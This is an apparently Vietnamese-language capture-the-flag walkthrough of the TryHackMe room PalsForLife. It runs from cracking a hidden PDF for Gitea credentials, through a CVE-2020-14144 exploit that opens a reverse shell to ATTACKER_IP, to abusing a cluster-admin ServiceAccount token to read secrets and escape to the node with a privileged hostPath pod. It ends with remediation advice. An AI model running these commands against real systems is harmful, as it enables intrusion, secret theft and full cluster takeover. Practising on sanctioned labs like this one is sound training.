@@ -1,0 +1,187 @@
+---
+title: 'PalsForLife'
+description: 'Box k3s: crack PDF ẩn lấy creds Gitea, khai thác CVE-2020-14144 để có shell trong pod, rồi lợi dụng token ServiceAccount cluster-admin để đọc secret cluster và tạo privileged hostPath pod để lên root trên node.'
+date: 2026-03-30
+platform: tryhackme
+room: 'PalsForLife'
+roomUrl: 'https://tryhackme.com/room/palsforlife'
+difficulty: medium
+tags:
+  - 'kubernetes'
+  - 'container-escape'
+  - 'cve'
+  - 'rce'
+  - 'password-cracking'
+  - 'privesc'
+  - 'linux'
+vulnClasses:
+  - 'authenticated remote code execution'
+  - 'insecure kubernetes rbac'
+  - 'privileged container escape'
+translation: done
+draft: false
+---
+
+## **TryHackMe: PalsForLife — Gitea RCE vào pod, rồi token cluster-admin để lên root trên node**
+
+_Một walkthrough cho phòng "PalsForLife" của TryHackMe: một box Kubernetes k3s, nơi ta crack một PDF ẩn để lấy thông tin đăng nhập Gitea, bắn một Gitea authenticated RCE (CVE-2020-14144) để đặt chân vào một pod, rồi phát hiện token ServiceAccount mặc định của pod đó là cluster-admin — đủ để đọc mọi secret của cluster và lên lịch một privileged pod mount filesystem của host để lấy root trên node._
+
+> PalsForLife là máy huấn luyện được cấp phép trên TryHackMe; mọi thao tác ở đây đều thực hiện trên một mục tiêu luyện tập hợp pháp. Mật khẩu đã crack, token ServiceAccount, và tất cả flag được che — các giá trị `<redacted>` hoặc `flag{<redacted>}` là thật trên máy nhưng được giữ kín ở đây.
+
+---
+
+### **TL;DR — toàn bộ chuỗi**
+
+<Callout type="tldr">
+
+Quét cổng cho thấy một cluster **k3s**: kube-apiserver (6443), kubelet (10250), một site nginx (30180), và **Gitea** (31111), tất cả đều chặn xác thực → một chuỗi base64 dưới `/team` giải ra một **PDF có mật khẩu**; `pdf2john` + rockyou crack nó, và PDF chứa một mật khẩu → đăng nhập Gitea với tư cách **leeroy** → Gitea 1.12.5 gục trước **CVE-2020-14144** (authenticated RCE) cho shell dưới `git` bên trong pod `gitea-0` (flag2) → token ServiceAccount mặc định của pod là **cluster-admin** (`*.* [*]`) → đọc một `Secret` của cluster để lấy flag3, rồi lên lịch một **privileged pod hostPath-mount** **`/`** → `kubectl exec` vào nó → **root trên node**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+Các chứng chỉ TLS (CN `k3s`, SAN cho `kubernetes.default.svc`) lộ ngay bản chất — đây là một node Kubernetes:
+
+```text
+22/tcp     OpenSSH 7.6p1
+6443/tcp   k3s kube-apiserver (HTTPS)   -> 401 Unauthorized
+10250/tcp  kubelet API (HTTPS)          -> 401 Unauthorized
+30180/tcp  nginx 1.21.0                 -> 403, but /team exists
+31111/tcp  Gitea 1.12.5
+31112/tcp  OpenSSH 7.5 (gitea container)
+```
+
+### **Điểm yếu: một token của pod sở hữu cả cluster**
+
+Các lỗi mức ứng dụng (một PDF crack được, một Gitea cũ) chỉ cho ta shell trong một container. Điều biến PalsForLife thành chiếm quyền toàn diện là một cấu hình sai của Kubernetes: ServiceAccount mặc định mount vào pod Gitea được gắn vào **cluster-admin**.
+
+<Callout type="insight">
+
+Mọi pod đều được mount một token ServiceAccount tại `/var/run/secrets/kubernetes.io/serviceaccount/token`, và đáng ra nó gần như vô hại. Ở đây thì không: `kubectl auth can-i --list` với token đó trả về `*.* [*]` — toàn quyền **cluster-admin**. Vậy nên ngay khoảnh khắc bạn chạy được mã trong _bất kỳ_ pod nào, bạn sở hữu cả cluster: đọc được mọi `Secret` và lên lịch một **privileged pod bind-mount** **`/`** **của host**, bước thẳng ra khỏi container lên node với quyền root.
+
+</Callout>
+
+### **Bước 1 — crack PDF ẩn để lấy thông tin Gitea**
+
+Site nginx (30180) lộ `/team`, nơi chứa một chuỗi base64. Giải ra một PDF có mật khẩu, rồi crack PDF:
+
+```text
+cat base64.txt | base64 -d > uninteresting_file.pdf
+pdf2john uninteresting_file.pdf > hash_pdf
+john --wordlist=rockyou.txt hash_pdf     # -> cracked (value redacted)
+```
+
+Mở PDF bằng mật khẩu đã crack sẽ lộ một mật khẩu ứng dụng: `<redacted>`.
+
+### **Bước 2 — API Kubernetes bị khóa, nên chuyển sang Gitea**
+
+Truy cập ẩn danh vào các API cluster bị từ chối, nên mật khẩu vừa lấy phải đi chỗ khác:
+
+```text
+curl -k https://$IP:6443/api/v1      # 401 Unauthorized
+curl -k https://$IP:10250/pods       # Unauthorized
+```
+
+Gitea trên 31111 liệt kê một user **leeroy**. Mật khẩu từ PDF cho ta đăng nhập thành leeroy (repo của anh ta thậm chí lộ một webhook secret).
+
+### **Bước 3 — Gitea authenticated RCE (CVE-2020-14144) → shell trong pod**
+
+Gitea 1.12.5 dính authenticated RCE qua tính năng git-hooks:
+
+```text
+searchsploit gitea            # Gitea 1.12.5 - RCE (Authenticated) -> 49571.py
+python3 49571.py -t http://$IP:31111 -u 'leeroy' -p '<redacted>' -I $ATTACKER_IP -P 4444
+# reverse shell:
+# uid=1000(git) ... hostname: gitea-0   (we are inside a pod)
+```
+
+Ổn định shell (ví dụ một PTY qua `socat`) rồi lấy flag đầu tiên trong container:
+
+```text
+find / -type f -name 'flag*.txt' 2>/dev/null
+cat /root/..*/flag2.txt       # flag{<redacted>}
+```
+
+### **Bước 4 — lấy token ServiceAccount, xác nhận cluster-admin**
+
+```text
+cat /var/run/secrets/kubernetes.io/serviceaccount/token    # JWT (redacted)
+
+kubectl --server https://$IP:6443 --token '<redacted>' --insecure-skip-tls-verify auth can-i --list
+# Resources  Verbs
+# *.*        [*]        <- cluster-admin
+```
+
+### **Bước 5 — đọc secret cluster (flag3) và thoát ra node (root)**
+
+Trước hết là chiến lợi phẩm dễ — secret của cluster:
+
+```text
+kubectl ... get secrets --all-namespaces
+# kube-system   flag3   Opaque
+kubectl ... get secret flag3 -n kube-system -o yaml   # data.flag3.txt (base64) -> flag{<redacted>}
+```
+
+Rồi đến node. Lên lịch một privileged pod bind-mount host root, và exec vào:
+
+```text
+cat > pod.yaml <<'EOF'
+apiVersion: v1
+kind: Pod
+metadata:
+  name: pod
+spec:
+  containers:
+  - name: pod
+    image: gitea/gitea:1.5.1
+    volumeMounts:
+    - name: hostvolume
+      mountPath: /pod
+    securityContext:
+      privileged: true
+  volumes:
+  - name: hostvolume
+    hostPath:
+      path: /
+EOF
+
+kubectl ... create -f pod.yaml
+kubectl ... exec -it pod -- /bin/bash
+bash-4.4# whoami; cat /pod/root/root.txt
+# root ; flag{<redacted>}
+```
+
+Toàn bộ filesystem của host được mount tại `/pod`, nên `/pod/root/root.txt` chính là root flag của node — và mọi thứ khác trên máy cũng là của ta.
+
+### **Mức độ ảnh hưởng**
+
+<Callout type="critical">
+
+**Nghiêm trọng — chiếm toàn bộ cluster và node.** RCE mức ứng dụng (CVE-2020-14144, \~**CVSS 8.8**) đã tệ, nhưng ServiceAccount cluster-admin biến một chỗ đứng trong một pod thành quyền kiểm soát toàn bộ cluster Kubernetes và mọi node bên dưới: toàn bộ secret bị lấy, workload đặc quyền tùy ý được lên lịch, và root trên host qua một hostPath mount. Bán kính thiệt hại = mọi thứ cluster đang chạy.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Không bao giờ gắn ServiceAccount mặc định vào cluster-admin.** Cấp cho mỗi workload một SA riêng với RBAC tối thiểu, và đặt `automountServiceAccountToken: false` ở những pod không gọi API.
+2. **Áp Pod Security.** Một admission controller (Pod Security Admission / luật OPA/Kyverno) nên từ chối `privileged: true` và mount `hostPath` — chỉ riêng hai thứ đó đã là chiếm node.
+3. **Vá Gitea.** 1.12.5 có authenticated RCE đã biết (CVE-2020-14144); giữ bản mới và hạn chế ai được push git hook.
+4. **Đừng để secret trong file chạm được.** Một PDF base64 với mật khẩu crack được bằng rockyou không phải bảo vệ; hãy xoay mật khẩu đã lộ.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Trong Kubernetes, một pod shell là câu hỏi cấp cluster, không phải cấp container.** Luôn kiểm tra `auth can-i --list` với token SA được mount — một token thừa quyền là privesc nhanh nhất.
+- **`privileged: true`** **+** **`hostPath: /`** **là một cú breakout ra node**, không bàn cãi. Nếu lên lịch được pod, bạn sở hữu mọi node.
+- **Chuỗi các mắt xích yếu thắng một bức tường mạnh.** PDF crack được → mật khẩu dùng lại → Gitea cũ → token thần thánh: mỗi bước đều nhỏ.
+- **Chứng chỉ làm lộ kiến trúc.** Các SAN của k3s nói cho ta biết đây là Kubernetes trước cả khi ta chạm vào một service nào.
+
+Cảm ơn bạn đã đọc. PalsForLife là một lời nhắc tuyệt vời rằng RCE cấp container và chiếm quyền cấp cluster chỉ cách nhau đúng một token thừa quyền.
